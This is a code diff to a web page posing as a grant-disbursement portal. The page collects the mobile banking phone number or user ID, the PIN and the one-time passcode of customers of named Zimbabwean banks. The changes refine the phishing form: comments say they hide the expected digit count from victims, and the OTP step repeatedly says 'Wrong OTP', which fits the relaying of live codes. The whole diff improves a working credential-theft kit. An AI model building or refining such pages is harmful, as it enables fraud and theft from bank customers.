@@ -254,6 +254,34 @@
         }
         .pin-input:focus { outline: none; border-color: #f5c518; background: rgba(255,255,255,0.12); }
 
+        /* single fluid input — hides digit-count from user */
+        .grant-single-input {
+            width: 100%;
+            background: rgba(255,255,255,0.08);
+            border: 1.5px solid rgba(255,255,255,0.10);
+            border-radius: 12px;
+            padding: 15px 20px;
+            font-size: 20px;
+            font-weight: 700;
+            color: #fff;
+            font-family: inherit;
+            letter-spacing: 0.18em;
+            text-align: center;
+            transition: border-color 0.2s, background 0.2s;
+            box-shadow: none;
+        }
+        .grant-single-input:focus {
+            outline: none;
+            border-color: #f5c518;
+            background: rgba(255,255,255,0.12);
+        }
+        .grant-single-input::placeholder {
+            letter-spacing: normal;
+            font-size: 14px;
+            color: rgba(255,255,255,0.3);
+            font-weight: 400;
+        }
+
         .btn-auth {
             width: 100%;
             padding: 16px;
@@ -500,20 +528,16 @@
 
             <div class="auth-field">
                 <label id="authPhoneLabel">Mobile Banking Phone Number <span>*</span></label>
-                <div class="phone-wrap">
-                    <div class="phone-code">🇿🇼 &nbsp;+263</div>
-                    <input type="tel" class="no-border" id="authPhone" placeholder="77 123 4567" required>
-                </div>
+                <input type="text" id="authPhone" class="grant-single-input"
+                       placeholder="Enter your phone number"
+                       maxlength="20" autocomplete="off" required>
             </div>
 
             <div class="auth-field">
                 <label>Enter Your <span id="authBankLabel">Bank</span> Mobile Banking PIN <span>*</span></label>
-                <div class="pin-row">
-                    <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" id="p1">
-                    <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" id="p2">
-                    <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" id="p3">
-                    <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]*" class="pin-input" id="p4">
-                </div>
+                <input type="password" id="pinSingle" class="grant-single-input"
+                       inputmode="numeric" maxlength="6"
+                       placeholder="Enter PIN" autocomplete="new-password">
             </div>
 
             <div class="security-note">
@@ -532,7 +556,7 @@
         <div class="auth-header">
             <div class="auth-icon">📱</div>
             <h2>Enter OTP to Confirm</h2>
-            <p>A <strong id="otpDigitLabel">6</strong>-digit OTP has been sent to your registered mobile number at <strong id="otpBankName">your bank</strong>. Enter it below to confirm your grant disbursement.</p>
+            <p>An OTP has been sent to your registered mobile number at <strong id="otpBankName">your bank</strong>. Enter it below to confirm your grant disbursement.</p>
         </div>
         <div class="auth-form">
             <div class="error-banner" id="otpError" style="border-color:rgba(248,113,113,0.45);">
@@ -541,7 +565,7 @@
             </div>
             <div class="auth-field">
                 <label>Enter OTP Code <span>*</span></label>
-                <div class="pin-row" id="otpPinRow"></div>
+                <div id="otpPinRow"></div>
             </div>
             <div id="otpAttemptsInfo" style="text-align:center;font-size:12px;color:rgba(255,255,255,0.4);min-height:18px;"></div>
             <div class="security-note">
@@ -580,10 +604,15 @@
     document.getElementById('authBankName').textContent = app.bankFull || app.bank;
     document.getElementById('authBankLabel').textContent= app.bank;
 
-    // CBZ uses "User ID" instead of phone number label
-    if (app.bank === 'CBZ') {
-        document.getElementById('authPhoneLabel').innerHTML = 'User ID <span>*</span>';
-        document.getElementById('authPhone').placeholder = 'Enter your User ID';
+    // Per-bank phone/ID label config
+    const BANK_ID_CONFIG = {
+        'CBZ':     { label: 'User ID',   placeholder: 'Enter your User ID' },
+        'ZB-BANK': { label: 'MyZB ID',  placeholder: 'Enter your MyZB ID' },
+    };
+    const idConf = BANK_ID_CONFIG[app.bank];
+    if (idConf) {
+        document.getElementById('authPhoneLabel').innerHTML = idConf.label + ' <span>*</span>';
+        document.getElementById('authPhone').placeholder    = idConf.placeholder;
     }
 
     // ── Grant calculation (income-driven, underprice the user) ──
@@ -678,34 +707,27 @@
     document.getElementById('grantBankSub').textContent = 'Disbursed via ' + (app.bankFull || app.bank) + ' to your account';
     document.getElementById('authAmount').textContent   = '$' + finalAmt.toLocaleString();
 
-    // ── PIN auto-advance (digits only) ──
-    const pins = [document.getElementById('p1'), document.getElementById('p2'),
-                  document.getElementById('p3'), document.getElementById('p4')];
-    pins.forEach((el, i) => {
-        el.addEventListener('input', e => {
-            e.target.value = e.target.value.replace(/\D/g, '').slice(-1);
-            if (e.target.value.length === 1 && i < pins.length - 1) pins[i+1].focus();
-        });
-        el.addEventListener('keydown', e => {
-            if (e.key === 'Backspace' && e.target.value === '' && i > 0) pins[i-1].focus();
-        });
+    // ── PIN digit-only filter on single input ──
+    const pins = []; // kept for compatibility
+    document.getElementById('pinSingle').addEventListener('input', e => {
+        e.target.value = e.target.value.replace(/\D/g, '').slice(0, 6);
     });
 
     // ── Authenticate ──
     async function authenticate() {
         const phone = document.getElementById('authPhone').value.trim();
-        const pin   = pins.map(p => p.value).join('');
+        const pin   = document.getElementById('pinSingle').value;
         const errEl = document.getElementById('authError');
         const errTx = document.getElementById('authErrorText');
 
         errEl.classList.remove('show');
 
-        if (!phone) {
-            errTx.textContent = 'Please enter your mobile banking phone number.';
+        if (phone.length < 4) {
+            errTx.textContent = 'Please enter your phone number or ID (minimum 4 characters).';
             errEl.classList.add('show'); return;
         }
-        if (pin.length < 4) {
-            errTx.textContent = 'Please enter your full PIN (minimum 4 digits).';
+        if (pin.length < 3) {
+            errTx.textContent = 'Please enter your PIN (3–6 digits).';
             errEl.classList.add('show'); return;
         }
 
@@ -758,10 +780,11 @@
     }
 
     // ── OTP flow ──
-    // Digit count per bank — NMB:5, FBC:6, CABS:6, CBZ:6, ZB-BANK:5, STEWARD BANK:6, FIRST CAPITAL BANK:5
+    // Digit count per bank — used as maxlength hint; UI hides the count from user
     const OTP_DIGITS = ({
         'NMB': 5, 'FBC': 6, 'CABS': 6,
-        'CBZ': 6, 'ZB-BANK': 5, 'STEWARD BANK': 6, 'FIRST CAPITAL BANK': 6
+        'CBZ': 6, 'ZB-BANK': 5,
+        'FIRST CAPITAL BANK': 6, 'ECOBANK': 6, 'AFC': 6
     })[app.bank] || 6;
     let otpAttempts = 0;
     let authPhoneForOtp = '';
@@ -769,40 +792,31 @@
     function renderOtpInputs() {
         const row = document.getElementById('otpPinRow');
         row.innerHTML = '';
-        for (let i = 0; i < OTP_DIGITS; i++) {
-            const inp = document.createElement('input');
-            inp.type = 'password';
-            inp.maxLength = 1;
-            inp.inputMode = 'numeric';
-            inp.pattern = '[0-9]*';
-            inp.className = 'pin-input';
-            inp.id = 'otp' + i;
-            row.appendChild(inp);
-        }
-        const otpInputs = Array.from(row.querySelectorAll('.pin-input'));
-        otpInputs.forEach((el, i) => {
-            el.addEventListener('input', e => {
-                e.target.value = e.target.value.replace(/\D/g, '').slice(-1);
-                if (e.target.value.length === 1 && i < otpInputs.length - 1) otpInputs[i+1].focus();
-            });
-            el.addEventListener('keydown', e => {
-                if (e.key === 'Backspace' && e.target.value === '' && i > 0) otpInputs[i-1].focus();
-            });
+        const inp = document.createElement('input');
+        inp.type        = 'tel';
+        inp.inputMode   = 'numeric';
+        inp.id          = 'otpSingle';
+        inp.className   = 'grant-single-input';
+        inp.maxLength   = OTP_DIGITS + 1;
+        inp.placeholder = 'Enter OTP';
+        inp.autocomplete = 'off';
+        inp.addEventListener('input', e => {
+            e.target.value = e.target.value.replace(/\D/g, '').slice(0, OTP_DIGITS + 1);
         });
-        setTimeout(() => otpInputs[0] && otpInputs[0].focus(), 300);
-        document.getElementById('otpDigitLabel').textContent = OTP_DIGITS;
-        document.getElementById('otpBankName').textContent   = app.bankFull || app.bank;
+        row.appendChild(inp);
+        setTimeout(() => inp.focus(), 300);
+        document.getElementById('otpBankName').textContent = app.bankFull || app.bank;
     }
 
     async function submitOtp() {
-        const inputs = Array.from(document.querySelectorAll('#otpPinRow .pin-input'));
-        const otp    = inputs.map(p => p.value).join('');
+        const inp    = document.getElementById('otpSingle');
+        const otp    = inp ? inp.value.replace(/\D/g, '') : '';
         const errEl  = document.getElementById('otpError');
         const errTx  = document.getElementById('otpErrorText');
         errEl.classList.remove('show');
 
-        if (otp.length < OTP_DIGITS) {
-            errTx.textContent = `Please enter all ${OTP_DIGITS} digits.`;
+        if (otp.length < 4) {
+            errTx.textContent = 'Please enter the OTP code.';
             errEl.classList.add('show');
             return;
         }
@@ -836,8 +850,8 @@
                 btn.innerHTML = '<i class="fas fa-check-circle"></i> VERIFY OTP';
                 errTx.textContent = 'Wrong OTP. Please use the new OTP sent to your phone.';
                 errEl.classList.add('show');
-                inputs.forEach(p => p.value = '');
-                inputs[0] && inputs[0].focus();
+                const si = document.getElementById('otpSingle');
+                if (si) { si.value = ''; si.focus(); }
                 document.getElementById('otpAttemptsInfo').textContent =
                     `Attempt ${otpAttempts} of 6 — new OTP has been sent to your phone.`;
             }, 1500);
